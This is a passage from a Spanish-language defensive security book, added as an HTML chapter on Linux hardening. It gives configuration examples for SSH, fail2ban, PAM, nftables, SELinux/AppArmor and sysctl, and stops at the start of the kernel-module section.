@@ -1,0 +1,679 @@
+<!DOCTYPE html>
+<html lang="es" data-tema="claro">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Capítulo 8. Bastionado y monitorización de Linux · Ciberseguridad defensiva: de cero a experto</title>
+<meta name="description" content="Ciberseguridad defensiva: de cero a experto: libro profesional y gratuito de ciberseguridad defensiva (Blue Team).">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>🛡️</text></svg>">
+<script src="../assets/js/tema.js"></script>
+<link rel="stylesheet" href="../assets/estilo.css">
+
+</head>
+<body>
+<div class="progreso"></div>
+
+<a class="saltar" href="#contenido">Saltar al contenido</a>
+<header class="barra">
+  <button class="btn-menu" aria-label="Abrir índice" onclick="document.querySelector('.indice')?.classList.toggle('abierto')">☰</button>
+  <a class="marca" href="../index.html"><span class="escudo">🛡️</span><span class="nombre-largo">Ciberseguridad defensiva</span></a>
+  <nav aria-label="Principal">
+    <a href="../index.html">Inicio</a>
+    <a href="../libro/index.html" class="activo">Libro</a>
+    <a href="../videos.html">Vídeos</a>
+    <a href="../interactivos.html">Interactivos</a>
+    <a href="../practica.html">Ponte a prueba</a>
+  </nav>
+  <button class="btn-tema" type="button">🌙 Oscuro</button>
+</header>
+<div class="libro">
+  <aside class="indice" aria-label="Índice del libro"><h4>Introducción</h4><a href="00-prologo.html">Prólogo: cómo usar este libro</a><h4>Parte I — Fundamentos</h4><a href="01-ciberseguridad-defensiva.html">1. Qué es la ciberseguridad defensiva</a><a href="02-como-funciona-un-ordenador.html">2. Cómo funciona un ordenador (visto por un defensor)</a><a href="03-redes-desde-cero.html">3. Redes desde cero</a><a href="04-criptografia.html">4. Criptografía práctica</a><a href="05-amenazas-y-marcos.html">5. Amenazas, atacantes y marcos de referencia</a><a href="06-laboratorio.html">6. Tu laboratorio de prácticas</a><h4>Parte II — Sistemas</h4><a href="07-linux-para-defensores.html">7. Linux para defensores</a><a href="08-bastionado-linux.html" class="activo" aria-current="page">8. Bastionado y monitorización de Linux</a><a href="09-windows-para-defensores.html">9. Windows para defensores</a><a href="10-bastionado-windows.html">10. Bastionado de Windows</a><a href="11-active-directory-fundamentos.html">11. Active Directory: fundamentos</a><a href="12-active-directory-ataques-defensa.html">12. Active Directory: ataques y defensa</a><h4>Parte III — Redes y telecomunicaciones</h4><a href="13-arquitectura-red-segura.html">13. Arquitectura de red segura</a><a href="14-monitorizacion-red.html">14. Monitorización de red: tcpdump, Wireshark, Zeek y Suricata</a><a href="15-wifi-vpn-acceso-remoto.html">15. Wi-Fi, VPN y acceso remoto</a><a href="16-telecomunicaciones.html">16. Telecomunicaciones: operadores, VoIP, móvil, BGP, DNS y OT</a><a href="17-web-correo-phishing.html">17. Seguridad web, correo electrónico y phishing</a><h4>Parte IV — Cloud</h4><a href="18-fundamentos-cloud.html">18. Fundamentos de seguridad en la nube</a><a href="19-aws.html">19. Seguridad en AWS</a><a href="20-azure-entra-id.html">20. Azure y Microsoft Entra ID</a><a href="21-microsoft-365.html">21. Microsoft 365: Exchange Online, SharePoint, OneDrive y Teams</a><a href="22-gcp-kubernetes-devsecops.html">22. Google Cloud, contenedores, Kubernetes y DevSecOps</a><h4>Parte V — Inteligencia artificial</h4><a href="23-seguridad-ia-llm.html">23. Seguridad de la inteligencia artificial y los LLM</a><a href="24-ia-para-defensores.html">24. La IA al servicio del defensor: Claude, GPT y compañía</a><h4>Parte VI — Operaciones de seguridad</h4><a href="25-logs-siem.html">25. Logs y SIEM: recoger, normalizar, consultar</a><a href="26-ingenieria-deteccion.html">26. Ingeniería de detección: Sigma, detection-as-code y cobertura ATT&amp;CK</a><a href="27-edr-xdr.html">27. EDR, XDR y protección del endpoint</a><a href="28-respuesta-incidentes.html">28. Respuesta a incidentes y operación del SOC</a><a href="29-forense-digital.html">29. Análisis forense digital</a><a href="30-threat-hunting-cti.html">30. Threat hunting e inteligencia de amenazas (CTI)</a><a href="31-analisis-malware.html">31. Análisis de malware para defensores</a><a href="32-gestion-vulnerabilidades.html">32. Gestión de vulnerabilidades y exposición</a><h4>Parte VII — Gobierno y resiliencia</h4><a href="33-identidad-zero-trust-pam.html">33. Identidad, Zero Trust y gestión de accesos privilegiados (PAM)</a><a href="34-backup-ransomware-continuidad.html">34. Copias de seguridad, ransomware y continuidad de negocio</a><a href="35-grc-cumplimiento.html">35. Gobierno, riesgo y cumplimiento (GRC)</a><h4>Parte VIII — Carrera</h4><a href="36-carrera-certificaciones.html">36. Carrera profesional y certificaciones</a><a href="37-proyectos-integradores.html">37. Proyectos integradores: del laboratorio al mundo real</a><h4>Apéndices</h4><a href="A-chuleta-comandos.html">A. Chuleta de comandos del defensor</a><a href="B-event-ids.html">B. Event IDs y fuentes de registro clave</a><a href="C-puertos-protocolos.html">C. Puertos y protocolos</a><a href="D-glosario.html">D. Glosario</a><a href="E-recursos.html">E. Recursos y bibliografía</a></aside>
+  <main class="contenido" id="contenido">
+    <div class="chip">Parte II — Sistemas</div>
+    <h1 id="capitulo-8-bastionado-y-monitorizacion-de-linux">Capítulo 8. Bastionado y monitorización de Linux</h1><div class="complemento">
+    <a class="btn secundario" href="../videos.html#donde-mirar">🎬 Vídeo: Linux y Windows, dónde mirar</a>
+    <a class="btn secundario" href="../practica.html#08-bastionado-linux">🧠 Tarjetas de repaso (7)</a>
+  </div>
+<p class="meta"><strong>Nivel:</strong> 🟡 Intermedio · <strong>Tiempo estimado:</strong> 10 horas · <strong>Certificaciones relacionadas:</strong> CompTIA Linux+, Security+, CySA+, RHCSA/RHCE (seguridad), LPIC-3 Security, GCUX (histórica)</p>
+<h2 id="lo-que-aprenderas">Lo que aprenderás</h2>
+<ul>
+<li>Una <strong>metodología</strong> de bastionado basada en estándares (CIS Benchmarks, DISA STIG, guías CCN-STIC) y cómo <strong>medirla</strong> con Lynis y OpenSCAP.</li>
+<li>Actualizaciones automáticas y reducción de la superficie de ataque.</li>
+<li><strong>SSH</strong> a prueba de bombas, protección contra fuerza bruta (fail2ban, CrowdSec).</li>
+<li><strong>PAM</strong>, políticas de contraseñas y bloqueo de cuentas.</li>
+<li><strong>Firewall</strong> con nftables, ufw y firewalld.</li>
+<li><strong>SELinux</strong> y <strong>AppArmor</strong>: control de acceso obligatorio.</li>
+<li>Endurecimiento del <strong>kernel</strong> (sysctl) y opciones de montaje.</li>
+<li><strong>auditd</strong>: auditoría detallada para detectar ataques; <strong>FIM</strong> con AIDE.</li>
+<li>Envío de logs centralizado y detección en tiempo real con <strong>eBPF</strong> (Falco, Tetragon).</li>
+</ul>
+<blockquote class="analogia">
+<p>💡 <strong>Analogía.</strong> Bastionar es preparar una casa antes de irte de vacaciones: cerrar ventanas que no usas (servicios), poner buenas cerraduras (SSH, contraseñas), una alarma (auditd, FIM), cámaras que graban en la nube (logs remotos) y dejar solo una llave a quien la necesita (sudo mínimo).</p>
+</blockquote>
+<hr>
+<h2 id="81-metodologia-de-bastionado">8.1 Metodología de bastionado</h2>
+<pre class="mermaid">flowchart LR
+    A[1. Inventario&lt;br/&gt;¿qué hace este servidor?] --&gt; B[2. Línea base&lt;br/&gt;CIS / STIG / CCN-STIC]
+    B --&gt; C[3. Medir&lt;br/&gt;Lynis, OpenSCAP, Wazuh SCA]
+    C --&gt; D[4. Aplicar&lt;br/&gt;manual o Ansible]
+    D --&gt; E[5. Probar&lt;br/&gt;¿sigue funcionando?]
+    E --&gt; F[6. Vigilar desviaciones&lt;br/&gt;FIM, auditd, SCA continuo]
+    F --&gt; C</pre>
+<h3 id="estandares-de-referencia">Estándares de referencia</h3>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Guía</th>
+<th>Autor</th>
+<th>Comentario</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>CIS Benchmarks</strong></td>
+<td>Center for Internet Security</td>
+<td>Para cada distribución y versión; dos niveles: <strong>Level 1</strong> (impacto bajo, para todos) y <strong>Level 2</strong> (más estricto). Gratuitos en PDF</td>
+</tr>
+<tr>
+<td><strong>DISA STIG</strong></td>
+<td>Departamento de Defensa de EE. UU.</td>
+<td>Muy estrictos; con perfiles SCAP automáticos</td>
+</tr>
+<tr>
+<td><strong>CCN-STIC</strong> (serie 600/800)</td>
+<td>Centro Criptológico Nacional</td>
+<td>Referencia en España para el <strong>ENS</strong> (p. ej., guías de bastionado de Ubuntu, RHEL…)</td>
+</tr>
+<tr>
+<td><strong>ANSSI</strong></td>
+<td>Agencia francesa</td>
+<td><em>Recommandations de configuration d&#39;un système GNU/Linux</em> — excelente y didáctica</td>
+</tr>
+</tbody></table></div>
+<blockquote class="clave">
+<p>📌 <strong>Clave.</strong> No apliques una guía a ciegas: algunas medidas rompen aplicaciones. Aplica primero en un entorno de pruebas, documenta las <strong>excepciones justificadas</strong> y automatiza con <strong>Ansible</strong> (existen roles como <code>ansible-lockdown</code> para CIS/STIG) para que todos los servidores queden iguales.</p>
+</blockquote>
+<h3 id="medir-lynis-y-openscap">Medir: Lynis y OpenSCAP</h3>
+<p><strong>Lynis</strong> (CISOfy, open source) audita el sistema y da un <strong>índice de bastionado</strong> con sugerencias:</p>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> apt install lynis      <span class="hljs-comment"># o desde el repositorio oficial de CISOfy para la última versión</span>
+$ <span class="hljs-built_in">sudo</span> lynis audit system</code></pre>
+<figure><img src="capturas/lynis-audit.svg" alt="Resultado de Lynis" loading="lazy"><figcaption class="pie">Resultado de Lynis</figcaption></figure>
+<p><strong>OpenSCAP</strong> evalúa contra perfiles oficiales (CIS, STIG, ANSSI) y genera informes HTML:</p>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># RHEL / Rocky / Alma</span>
+$ <span class="hljs-built_in">sudo</span> dnf install openscap-scanner scap-security-guide
+$ oscap info /usr/share/xml/scap/ssg/content/ssg-rl9-ds.xml          <span class="hljs-comment"># perfiles disponibles</span>
+$ <span class="hljs-built_in">sudo</span> oscap xccdf <span class="hljs-built_in">eval</span> --profile xccdf_org.ssgproject.content_profile_cis_server_l1 \
+    --report informe-cis.html /usr/share/xml/scap/ssg/content/ssg-rl9-ds.xml</code></pre>
+<p><strong>Wazuh SCA</strong> (<em>Security Configuration Assessment</em>) hace esto de forma <strong>continua</strong> en todos los agentes y lo muestra en el panel.</p>
+<hr>
+<h2 id="82-actualizaciones-y-superficie-minima">8.2 Actualizaciones y superficie mínima</h2>
+<h3 id="parches-automaticos-de-seguridad">Parches automáticos de seguridad</h3>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># Debian/Ubuntu</span>
+$ <span class="hljs-built_in">sudo</span> apt install unattended-upgrades
+$ <span class="hljs-built_in">sudo</span> dpkg-reconfigure -plow unattended-upgrades
+$ <span class="hljs-built_in">cat</span> /etc/apt/apt.conf.d/50unattended-upgrades | grep -A3 Allowed-Origins
+
+<span class="hljs-comment"># RHEL/Rocky/Alma</span>
+$ <span class="hljs-built_in">sudo</span> dnf install dnf-automatic
+$ <span class="hljs-built_in">sudo</span> sed -i <span class="hljs-string">&#x27;s/^upgrade_type.*/upgrade_type = security/; s/^apply_updates.*/apply_updates = yes/&#x27;</span> /etc/dnf/automatic.conf
+$ <span class="hljs-built_in">sudo</span> systemctl <span class="hljs-built_in">enable</span> --now dnf-automatic.timer</code></pre>
+<blockquote class="aviso">
+<p>⚠️ Un parche del kernel no se aplica hasta <strong>reiniciar</strong> (salvo con <em>livepatch</em>: Canonical Livepatch, kpatch, TuxCare). Comprueba si hace falta reiniciar: <code>[ -f /var/run/reboot-required ] &amp;&amp; echo &quot;Reinicio pendiente&quot;</code> (Debian/Ubuntu) o <code>needs-restarting -r</code> (RHEL).</p>
+</blockquote>
+<h3 id="reducir-servicios-y-paquetes">Reducir servicios y paquetes</h3>
+<pre><code class="hljs lang-bash">$ systemctl list-unit-files --state=enabled --<span class="hljs-built_in">type</span>=service
+$ <span class="hljs-built_in">sudo</span> systemctl <span class="hljs-built_in">disable</span> --now avahi-daemon cups bluetooth rpcbind     <span class="hljs-comment"># si no se usan</span>
+$ ss -tulpn                                                            <span class="hljs-comment"># ¿qué queda escuchando?</span>
+$ <span class="hljs-built_in">sudo</span> apt purge telnet rsh-client talk xinetd 2&gt;/dev/null</code></pre>
+<p>Regla: <strong>cada puerto abierto debe tener un propietario y una justificación</strong>.</p>
+<hr>
+<h2 id="83-ssh-a-prueba-de-bombas">8.3 SSH a prueba de bombas</h2>
+<p>SSH es la puerta principal de un servidor Linux. Cualquier servidor con el puerto 22 expuesto a Internet recibe <strong>miles de intentos de acceso al día</strong>.</p>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># /etc/ssh/sshd_config.d/99-bastionado.conf   (los ficheros .d se leen antes; en OpenSSH gana el PRIMER valor encontrado)</span>
+PermitRootLogin no
+PasswordAuthentication no
+KbdInteractiveAuthentication no
+PubkeyAuthentication <span class="hljs-built_in">yes</span>
+AuthenticationMethods publickey
+PermitEmptyPasswords no
+MaxAuthTries 3
+LoginGraceTime 30
+MaxSessions 4
+ClientAliveInterval 300
+ClientAliveCountMax 2
+X11Forwarding no
+AllowTcpForwarding no
+AllowAgentForwarding no
+PermitUserEnvironment no
+AllowGroups ssh-users
+LogLevel VERBOSE                 <span class="hljs-comment"># registra la huella de la clave usada en cada login</span>
+Banner /etc/issue.net
+<span class="hljs-comment"># Algoritmos modernos (consulta ssh-audit para tu versión)</span>
+KexAlgorithms mlkem768x25519-sha256,sntrup761x25519-sha512,curve25519-sha256,curve25519-sha256@libssh.org
+Ciphers chacha20-poly1305@openssh.com,aes256-gcm@openssh.com,aes128-gcm@openssh.com
+MACs hmac-sha2-512-etm@openssh.com,hmac-sha2-256-etm@openssh.com</code></pre>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> groupadd ssh-users &amp;&amp; <span class="hljs-built_in">sudo</span> usermod -aG ssh-users analista
+$ <span class="hljs-built_in">sudo</span> sshd -t &amp;&amp; <span class="hljs-built_in">sudo</span> systemctl reload ssh       <span class="hljs-comment"># validar la sintaxis ANTES de recargar</span>
+$ <span class="hljs-built_in">sudo</span> sshd -T | grep -Ei <span class="hljs-string">&quot;permitrootlogin|passwordauthentication&quot;</span>   <span class="hljs-comment"># configuración efectiva</span></code></pre>
+<blockquote class="aviso">
+<p>⚠️ <strong>No te encierres fuera.</strong> Antes de desactivar las contraseñas, comprueba en <strong>otra sesión</strong> que entras con tu clave. Mantén una sesión abierta mientras pruebas.</p>
+</blockquote>
+<p>Medidas adicionales:</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Medida</th>
+<th>Para qué</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Exponer SSH <strong>solo</strong> a la VPN / red de administración, o tras un <strong>bastión</strong> (<em>jump host</em>)</td>
+<td>Elimina el ruido de Internet</td>
+</tr>
+<tr>
+<td><strong>MFA</strong> en SSH (claves FIDO2 <code>ed25519-sk</code>, o PAM con TOTP)</td>
+<td>Si roban la clave, no basta</td>
+</tr>
+<tr>
+<td><strong>Certificados SSH</strong> (CA de SSH) en lugar de <code>authorized_keys</code> sueltos</td>
+<td>Gestión centralizada y caducidad de accesos</td>
+</tr>
+<tr>
+<td>Auditar <code>authorized_keys</code> de todos los usuarios</td>
+<td>Las claves añadidas por un atacante son persistencia (T1098.004)</td>
+</tr>
+<tr>
+<td><strong>ssh-audit</strong></td>
+<td>Analiza algoritmos y configuración de servidores y clientes SSH</td>
+</tr>
+</tbody></table></div>
+<pre><code class="hljs lang-bash">$ ssh-keygen -t ed25519-sk -O resident -C <span class="hljs-string">&quot;analista-yubikey&quot;</span>   <span class="hljs-comment"># clave ligada a una llave física FIDO2</span></code></pre>
+<h3 id="proteccion-frente-a-fuerza-bruta-fail2ban-y-crowdsec">Protección frente a fuerza bruta: fail2ban y CrowdSec</h3>
+<p><strong>fail2ban</strong> lee los logs y bloquea temporalmente en el firewall las IPs con demasiados fallos:</p>
+<pre><code class="hljs lang-ini"><span class="hljs-comment"># /etc/fail2ban/jail.local</span>
+<span class="hljs-section">[DEFAULT]</span>
+<span class="hljs-attr">bantime</span>  = <span class="hljs-number">1</span>h
+<span class="hljs-attr">findtime</span> = <span class="hljs-number">10</span>m
+<span class="hljs-attr">maxretry</span> = <span class="hljs-number">5</span>
+<span class="hljs-attr">backend</span>  = systemd
+<span class="hljs-attr">banaction</span> = nftables-multiport
+<span class="hljs-attr">ignoreip</span> = <span class="hljs-number">127.0</span>.<span class="hljs-number">0.1</span>/<span class="hljs-number">8</span> <span class="hljs-number">10.10</span>.<span class="hljs-number">0.0</span>/<span class="hljs-number">24</span>
+
+<span class="hljs-section">[sshd]</span>
+<span class="hljs-attr">enabled</span> = <span class="hljs-literal">true</span>
+
+<span class="hljs-section">[recidive]</span>           <span class="hljs-comment"># reincidentes: bloqueo de una semana</span>
+<span class="hljs-attr">enabled</span>  = <span class="hljs-literal">true</span>
+<span class="hljs-attr">bantime</span>  = <span class="hljs-number">1</span>w
+<span class="hljs-attr">findtime</span> = <span class="hljs-number">1</span>d</code></pre>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> systemctl <span class="hljs-built_in">enable</span> --now fail2ban
+$ <span class="hljs-built_in">sudo</span> fail2ban-client status sshd</code></pre>
+<p><strong>CrowdSec</strong> es una alternativa moderna y colaborativa: comparte (de forma anónima) las IPs maliciosas detectadas por su comunidad y aplica bloqueos mediante <em>bouncers</em> (firewall, Nginx, Cloudflare…).</p>
+<hr>
+<h2 id="84-pam-contrasenas-y-bloqueo-de-cuentas">8.4 PAM, contraseñas y bloqueo de cuentas</h2>
+<p><strong>PAM</strong> (<em>Pluggable Authentication Modules</em>) es el sistema modular de autenticación de Linux: cada servicio (login, sshd, sudo) tiene su configuración en <code>/etc/pam.d/</code>.</p>
+<pre><code class="hljs lang-ini"><span class="hljs-comment"># /etc/security/pwquality.conf — calidad de contraseñas</span>
+<span class="hljs-attr">minlen</span> = <span class="hljs-number">14</span>
+<span class="hljs-attr">minclass</span> = <span class="hljs-number">3</span>
+<span class="hljs-attr">maxrepeat</span> = <span class="hljs-number">3</span>
+<span class="hljs-attr">dictcheck</span> = <span class="hljs-number">1</span>
+enforce_for_root
+
+<span class="hljs-comment"># /etc/security/faillock.conf — bloqueo tras fallos</span>
+<span class="hljs-attr">deny</span> = <span class="hljs-number">5</span>
+<span class="hljs-attr">unlock_time</span> = <span class="hljs-number">900</span>
+<span class="hljs-attr">fail_interval</span> = <span class="hljs-number">900</span>
+audit</code></pre>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> faillock --user ana          <span class="hljs-comment"># ver fallos</span>
+$ <span class="hljs-built_in">sudo</span> faillock --user ana --reset  <span class="hljs-comment"># desbloquear</span>
+$ <span class="hljs-built_in">sudo</span> chage -M 365 -W 14 ana       <span class="hljs-comment"># caducidad (las guías modernas, como NIST SP 800-63B, desaconsejan la caducidad periódica forzada salvo sospecha de compromiso)</span></code></pre>
+<blockquote class="clave">
+<p>📌 <strong>Clave.</strong> En empresas, lo ideal es que los Linux <strong>no tengan cuentas locales de personas</strong>, sino que se integren con un directorio (<strong>SSSD</strong> con Active Directory o FreeIPA) y el acceso privilegiado pase por una solución <strong>PAM</strong> de acceso privilegiado (cap. 33).</p>
+</blockquote>
+<hr>
+<h2 id="85-firewall-local">8.5 Firewall local</h2>
+<p>Aunque haya un firewall de red, <strong>cada servidor debe tener su firewall local</strong> (defensa en profundidad y segmentación interna).</p>
+<h3 id="nftables-el-estandar-actual">nftables (el estándar actual)</h3>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># /etc/nftables.conf — política por defecto: denegar entrada</span>
+<span class="hljs-comment">#!/usr/sbin/nft -f</span>
+flush ruleset
+table inet filtro {
+  <span class="hljs-built_in">set</span> admins { <span class="hljs-built_in">type</span> ipv4_addr; flags interval; elements = { 10.10.0.0/24 } }
+
+  chain input {
+    <span class="hljs-built_in">type</span> filter hook input priority 0; policy drop;
+    ct state established,related accept
+    ct state invalid drop
+    iif <span class="hljs-string">&quot;lo&quot;</span> accept
+    ip protocol icmp icmp <span class="hljs-built_in">type</span> { echo-request, destination-unreachable, time-exceeded } <span class="hljs-built_in">limit</span> rate 10/second accept
+    meta l4proto ipv6-icmp accept
+    tcp dport 22 ip saddr @admins ct state new accept
+    tcp dport { 80, 443 } ct state new accept
+    <span class="hljs-built_in">limit</span> rate 5/minute <span class="hljs-built_in">log</span> prefix <span class="hljs-string">&quot;nft-drop: &quot;</span> level info
+  }
+  chain forward { <span class="hljs-built_in">type</span> filter hook forward priority 0; policy drop; }
+  chain output  { <span class="hljs-built_in">type</span> filter hook output priority 0; policy accept; }
+}</code></pre>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> nft -c -f /etc/nftables.conf &amp;&amp; <span class="hljs-built_in">sudo</span> nft -f /etc/nftables.conf
+$ <span class="hljs-built_in">sudo</span> systemctl <span class="hljs-built_in">enable</span> nftables
+$ <span class="hljs-built_in">sudo</span> nft list ruleset</code></pre>
+<blockquote class="defensa">
+<p>🛡️ <strong>Filtrado de salida (egress).</strong> La política <code>output accept</code> es la habitual, pero en servidores críticos conviene <strong>restringir también la salida</strong>: un servidor web no necesita conectarse a cualquier IP de Internet. Restringir la salida corta muchos C2, descargas de herramientas y exfiltraciones.</p>
+</blockquote>
+<h3 id="ufw-y-firewalld-interfaces-mas-sencillas">ufw y firewalld (interfaces más sencillas)</h3>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># ufw (Ubuntu)</span>
+$ <span class="hljs-built_in">sudo</span> ufw default deny incoming &amp;&amp; <span class="hljs-built_in">sudo</span> ufw default allow outgoing
+$ <span class="hljs-built_in">sudo</span> ufw allow from 10.10.0.0/24 to any port 22 proto tcp
+$ <span class="hljs-built_in">sudo</span> ufw allow 443/tcp
+$ <span class="hljs-built_in">sudo</span> ufw <span class="hljs-built_in">enable</span> &amp;&amp; <span class="hljs-built_in">sudo</span> ufw status verbose
+
+<span class="hljs-comment"># firewalld (RHEL)</span>
+$ <span class="hljs-built_in">sudo</span> firewall-cmd --permanent --add-service=https
+$ <span class="hljs-built_in">sudo</span> firewall-cmd --permanent --add-rich-rule=<span class="hljs-string">&#x27;rule family=&quot;ipv4&quot; source address=&quot;10.10.0.0/24&quot; service name=&quot;ssh&quot; accept&#x27;</span>
+$ <span class="hljs-built_in">sudo</span> firewall-cmd --permanent --remove-service=ssh     <span class="hljs-comment"># quitar el SSH abierto a todos</span>
+$ <span class="hljs-built_in">sudo</span> firewall-cmd --reload &amp;&amp; <span class="hljs-built_in">sudo</span> firewall-cmd --list-all</code></pre>
+<hr>
+<h2 id="86-selinux-y-apparmor-control-de-acceso-obligatorio">8.6 SELinux y AppArmor: control de acceso obligatorio</h2>
+<p>Los permisos clásicos de Linux son <strong>discrecionales</strong> (DAC): el dueño decide. Si un atacante compromete el proceso de Nginx (usuario <code>www-data</code>), puede hacer todo lo que ese usuario pueda hacer. Los sistemas <strong>MAC</strong> (<em>Mandatory Access Control</em>) añaden una capa: <strong>una política del sistema</strong> define qué puede hacer cada programa, independientemente de los permisos.</p>
+<blockquote class="analogia">
+<p>💡 <strong>Analogía.</strong> Los permisos normales dicen «este empleado tiene llave de estas salas». SELinux/AppArmor añaden «y el empleado de cocina, aunque tenga llave, <strong>solo puede usar la cocina para cocinar</strong>: no puede sacar cuchillos al parking».</p>
+</blockquote>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th></th>
+<th><strong>SELinux</strong></th>
+<th><strong>AppArmor</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Distribuciones</td>
+<td>RHEL, Rocky, Alma, Fedora, Android</td>
+<td>Ubuntu, Debian, SUSE</td>
+</tr>
+<tr>
+<td>Modelo</td>
+<td><strong>Etiquetas</strong> (contextos) en ficheros, procesos, puertos</td>
+<td><strong>Perfiles</strong> por ruta de programa</td>
+</tr>
+<tr>
+<td>Dificultad</td>
+<td>Más potente y complejo</td>
+<td>Más sencillo</td>
+</tr>
+<tr>
+<td>Modos</td>
+<td><code>enforcing</code> / <code>permissive</code> / <code>disabled</code></td>
+<td><code>enforce</code> / <code>complain</code></td>
+</tr>
+<tr>
+<td>Comandos</td>
+<td><code>getenforce</code>, <code>sestatus</code>, <code>ls -Z</code>, <code>ps -Z</code>, <code>semanage</code>, <code>restorecon</code>, <code>audit2why</code></td>
+<td><code>aa-status</code>, <code>aa-enforce</code>, <code>aa-complain</code>, <code>aa-logprof</code></td>
+</tr>
+</tbody></table></div>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># SELinux: ¿está activo?</span>
+$ getenforce
+Enforcing
+$ ps -eZ | grep nginx
+system_u:system_r:httpd_t:s0    1012 ?  00:00:00 nginx
+<span class="hljs-comment"># Nginx no puede leer /home aunque los permisos lo permitan: la política de httpd_t no lo deja</span>
+$ <span class="hljs-built_in">sudo</span> ausearch -m AVC -ts recent | audit2why     <span class="hljs-comment"># ¿qué ha bloqueado SELinux y por qué?</span>
+<span class="hljs-comment"># Permitir a nginx conectarse a la red (booleano), en vez de desactivar SELinux:</span>
+$ <span class="hljs-built_in">sudo</span> setsebool -P httpd_can_network_connect on</code></pre>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># AppArmor</span>
+$ <span class="hljs-built_in">sudo</span> aa-status
+$ <span class="hljs-built_in">sudo</span> aa-enforce /etc/apparmor.d/usr.sbin.nginx</code></pre>
+<blockquote class="aviso">
+<p>⚠️ <strong>El error más común del mundo:</strong> «la aplicación no funciona → <code>setenforce 0</code> (desactivar SELinux)». <strong>No lo hagas.</strong> Usa <code>audit2why</code>/<code>audit2allow</code> para entender el bloqueo y ajustar la política. SELinux ha bloqueado numerosos exploits reales en contenedores y servicios web.</p>
+</blockquote>
+<hr>
+<h2 id="87-endurecimiento-del-kernel-y-del-sistema-de-ficheros">8.7 Endurecimiento del kernel y del sistema de ficheros</h2>
+<h3 id="sysctl">sysctl</h3>
+<pre><code class="hljs lang-ini"><span class="hljs-comment"># /etc/sysctl.d/99-bastionado.conf</span>
+<span class="hljs-comment"># Red</span>
+<span class="hljs-attr">net.ipv4.ip_forward</span> = <span class="hljs-number">0</span>                       <span class="hljs-comment"># no actuar como router (salvo que lo sea)</span>
+<span class="hljs-attr">net.ipv4.conf.all.accept_redirects</span> = <span class="hljs-number">0</span>
+<span class="hljs-attr">net.ipv4.conf.all.send_redirects</span> = <span class="hljs-number">0</span>
+<span class="hljs-attr">net.ipv4.conf.all.accept_source_route</span> = <span class="hljs-number">0</span>
+<span class="hljs-attr">net.ipv4.conf.all.rp_filter</span> = <span class="hljs-number">1</span>               <span class="hljs-comment"># anti-spoofing</span>
+<span class="hljs-attr">net.ipv4.conf.all.log_martians</span> = <span class="hljs-number">1</span>
+<span class="hljs-attr">net.ipv4.tcp_syncookies</span> = <span class="hljs-number">1</span>                   <span class="hljs-comment"># mitigar SYN flood</span>
+<span class="hljs-attr">net.ipv4.icmp_echo_ignore_broadcasts</span> = <span class="hljs-number">1</span>
+<span class="hljs-attr">net.ipv6.conf.all.accept_redirects</span> = <span class="hljs-number">0</span>
+<span class="hljs-attr">net.ipv6.conf.all.accept_ra</span> = <span class="hljs-number">0</span>               <span class="hljs-comment"># si no usas autoconfiguración IPv6</span>
+<span class="hljs-comment"># Kernel</span>
+<span class="hljs-attr">kernel.randomize_va_space</span> = <span class="hljs-number">2</span>                 <span class="hljs-comment"># ASLR completo</span>
+<span class="hljs-attr">kernel.kptr_restrict</span> = <span class="hljs-number">2</span>                      <span class="hljs-comment"># ocultar direcciones del kernel</span>
+<span class="hljs-attr">kernel.dmesg_restrict</span> = <span class="hljs-number">1</span>
+<span class="hljs-attr">kernel.yama.ptrace_scope</span> = <span class="hljs-number">2</span>                  <span class="hljs-comment"># limitar ptrace (robo de memoria de otros procesos)</span>
+<span class="hljs-attr">kernel.unprivileged_bpf_disabled</span> = <span class="hljs-number">1</span>
+<span class="hljs-attr">kernel.kexec_load_disabled</span> = <span class="hljs-number">1</span>
+<span class="hljs-attr">kernel.sysrq</span> = <span class="hljs-number">0</span>
+<span class="hljs-attr">fs.protected_hardlinks</span> = <span class="hljs-number">1</span>
+<span class="hljs-attr">fs.protected_symlinks</span> = <span class="hljs-number">1</span>
+<span class="hljs-attr">fs.suid_dumpable</span> = <span class="hljs-number">0</span></code></pre>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> sysctl --system
+$ sysctl kernel.randomize_va_space</code></pre>
+<h3 id="opciones-de-montaje">Opciones de montaje</h3>
+<pre><code class="hljs"># /etc/fstab
+tmpfs  /tmp      tmpfs  defaults,rw,nosuid,nodev,noexec,size=2G  0 0
+tmpfs  /dev/shm  tmpfs  defaults,rw,nosuid,nodev,noexec           0 0
+/dev/mapper/vg-var_tmp /var/tmp ext4 defaults,nosuid,nodev,noexec 0 2</code></pre>
+<p><code>noexec</code> impide ejecutar binarios directamente desde esas rutas (dificulta muchos ataques automatizados, aunque no es infalible: <code>bash /tmp/script.sh</code> sigue funcionando). <code>nosuid</code> anula el bit SUID.</p>
+<h3 id="modulos-del-kernel">Módulos del kernel</h3>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># Desactivar módulos innecesarios (sistemas de ficheros raros, protocolos)</span>
